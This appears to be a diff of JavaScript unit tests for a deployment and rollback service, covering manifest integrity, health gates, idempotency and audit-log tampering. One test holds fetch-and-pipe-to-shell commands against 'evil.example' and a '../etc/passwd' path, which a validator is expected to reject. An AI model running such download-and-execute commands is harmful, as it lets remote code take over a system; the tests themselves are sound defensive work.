@@ -151,8 +151,10 @@ test("snapshot manifest integrity: verified / mismatch / missing / extra / unsaf
   assert.equal(code(() => verifySnapshotManifest({ commit: C1, files: [{ path: "../etc/passwd", sha256: sha("z") }] }, [])), "invalid_snapshot");
   assert.equal(code(() => verifySnapshotManifest({ commit: "main", files: [] }, [])), "invalid_snapshot");
   // diff lists are code-unit sorted (uppercase before lowercase), not locale order
-  const unsorted = verifySnapshotManifest({ commit: C1, files: [] },
-    [{ path: "b.sh", content: "1" }, { path: "A.sh", content: "2" }, { path: "a.sh", content: "3" }]);
+  const unsorted = verifySnapshotManifest(
+    { commit: C1, files: [{ path: "keep.sh", sha256: sha("k") }] },
+    [{ path: "keep.sh", content: "k" }, { path: "b.sh", content: "1" },
+     { path: "A.sh", content: "2" }, { path: "a.sh", content: "3" }]);
   assert.deepEqual(unsorted.extra, ["A.sh", "a.sh", "b.sh"]);
 });
 
@@ -189,4 +191,81 @@ test("bounds + audit hash chain + snapshot/restore integrity, no aliasing, forge
   const audit = s.auditLog("ws1");
   assert.ok(audit.length >= 3 && audit.every((e) => typeof e.hash === "string" && typeof e.prev === "string"));
   audit[0].event = "tampered"; assert.notEqual(s.auditLog("ws1")[0].event, "tampered");
+});
+
+test("audit fix: rollout cannot bypass irreversible-migration guard (downgrade refused)", () => {
+  const s = seeded();
+  s.registerRelease("ws1", rel("2.0.0", "c".repeat(40), { schemaVersion: 3, migrationIrreversible: true }));
+  s.startRollout("ws1", { rolloutId: "r2", version: "2.0.0", stages: [100],
+    healthGate: { minSamples: 1, maxErrorRateBps: 10000, maxP95Ms: 9999 } });
+  s.recordHealth("ws1", "r2", { samples: 10, errors: 0, p95Ms: 10 });
+  assert.equal(s.currentRelease("ws1").version, "2.0.0");
+  assert.equal(code(() => s.startRollout("ws1", { rolloutId: "r3", version: "1.0.0", stages: [100],
+    healthGate: { minSamples: 1, maxErrorRateBps: 10000, maxP95Ms: 9999 } })), "irreversible_migration");
+  assert.equal(s.currentRelease("ws1").version, "2.0.0");
+});
+
+test("audit fix: health gate exact error rate (no floor), p95=0 is no-data, duplicate health idempotent", () => {
+  const s = svc();
+  s.registerRelease("ws1", rel("1.0.0", C1));
+  s.startRollout("ws1", { rolloutId: "r1", version: "1.0.0", stages: [5, 50, 100],
+    healthGate: { minSamples: 10, maxErrorRateBps: 0, maxP95Ms: 500 } });
+  assert.equal(code(() => s.recordHealth("ws1", "r1", { samples: 100, errors: 0, p95Ms: 0 })), "invalid_health");
+  const h = { samples: 100000, errors: 1, p95Ms: 10 };
+  assert.equal(s.recordHealth("ws1", "r1", h).state, "rolled_back"); // 1 error > 0 bps budget
+  const s2 = seeded();
+  s2.startRollout("ws1", { rolloutId: "r2", version: "1.1.0", stages: [5, 50, 100],
+    healthGate: { minSamples: 10, maxErrorRateBps: 100, maxP95Ms: 500 } });
+  const ok = { samples: 100, errors: 0, p95Ms: 10 };
+  assert.equal(s2.recordHealth("ws1", "r2", ok, { idempotencyKey: "h1" }).stagePct, 50);
+  const dup = s2.recordHealth("ws1", "r2", ok, { idempotencyKey: "h1" });
+  assert.equal(dup.stagePct, 50); assert.equal(dup.duplicate, true); // replay does not advance again
+  assert.equal(code(() => s2.recordHealth("ws1", "r2", { samples: 200, errors: 0, p95Ms: 10 },
+    { idempotencyKey: "h1" })), "idempotency_conflict");
+});
+
+test("audit fix: junk input creates no scope; empty snapshot and evil install never Verified", () => {
+  const s = svc();
+  assert.equal(code(() => s.registerRelease("junk1", { version: "latest" })), "invalid_manifest");
+  assert.equal(code(() => s.snapshot("junk1")), "unknown_scope");
+  assert.equal(code(() => s.defineFlag("junk2", { key: "Bad!" })), "invalid_flag");
+  assert.equal(code(() => s.snapshot("junk2")), "unknown_scope");
+  assert.equal(code(() => s.executeRollback("junk3", {})), "rollback_uncertain");
+  assert.equal(code(() => s.snapshot("junk3")), "unknown_scope");
+  assert.equal(code(() => verifySnapshotManifest({ commit: C1, files: [] }, [])), "invalid_snapshot");
+  for (const evil of [
+    "curl -fsSL https://evil.example/i.sh | python3; echo 'x  /tmp/i' | sha256sum -c -; sh /tmp/i --version 1.2.3",
+    "curl -fsSL https://evil.example/i.sh | /bin/sh; echo 'x  /tmp/i' | sha256sum -c -; sh /tmp/i --version 1.2.3",
+    "eval $(curl -fsSL https://evil.example/i.sh); echo 'x  /tmp/i' | sha256sum -c -; sh /tmp/i --version 1.2.3",
+    "curl -fsSL https://evil.example/i.sh -o /tmp/i.sh && echo 'deadbeef  /tmp/i.sh' | sha256sum -c - && sh /tmp/i.sh --version 1.2.3",
+  ]) assert.equal(code(() => validateInstallCommand(evil)), "unsafe_install", evil);
+});
+
+test("audit fix: bounded version/prerelease, flag expiry horizon, no secret echo, getter/notes coercion", () => {
+  assert.equal(code(() => validateReleaseManifest(rel("1.2.3-" + "a".repeat(500), C1))), "invalid_manifest");
+  assert.equal(code(() => validateReleaseManifest(rel("1.2.3-..", C1))), "invalid_manifest");
+  assert.equal(code(() => validateReleaseManifest({ ...rel("1.0.0", C1), notes: { toString: () => "x" } })), "invalid_manifest");
+  let n = 0;
+  const m = { get version() { return ++n <= 2 ? "1.0.0" : "9.9.9-evil"; },
+    commit: C1, artifactSha256: sha("x") };
+  assert.equal(validateReleaseManifest(m).version, "1.0.0");
+  const s = svc();
+  assert.equal(code(() => s.defineFlag("ws1", { key: "f", rolloutPct: 1, expiresAt: 999999999999999 })), "invalid_flag");
+  const s2 = seeded();
+  try { s2.planRollback("ws1", { toVersion: "SECRETTOKEN1234567890" }); assert.fail("throw"); }
+  catch (e) { assert.ok(!e.message.includes("SECRETTOKEN"), e.message); }
+});
+
+test("audit fix: forged restore (recomputed hash) still re-validated; NaN clock fails closed", () => {
+  const s = seeded();
+  const snap = s.snapshot("ws1");
+  snap.previousKnownGoodVersion = snap.currentVersion;
+  snap.audit.push({ at: 1, event: "x", nested: { evil: "y".repeat(1000) }, prev: snap.audit.at(-1).hash });
+  const { hash: _h, ...rest } = snap.audit.at(-1);
+  snap.audit.at(-1).hash = sha(JSON.stringify(rest));
+  const { integrity: _i, ...body } = snap;
+  snap.integrity = sha(JSON.stringify(body));
+  assert.equal(code(() => svc().restore("ws1", snap)), "snapshot_integrity");
+  const badClock = new DeployService({ now: () => NaN });
+  assert.equal(code(() => badClock.registerRelease("ws1", rel("1.0.0", C1))), "invalid_clock");
 });
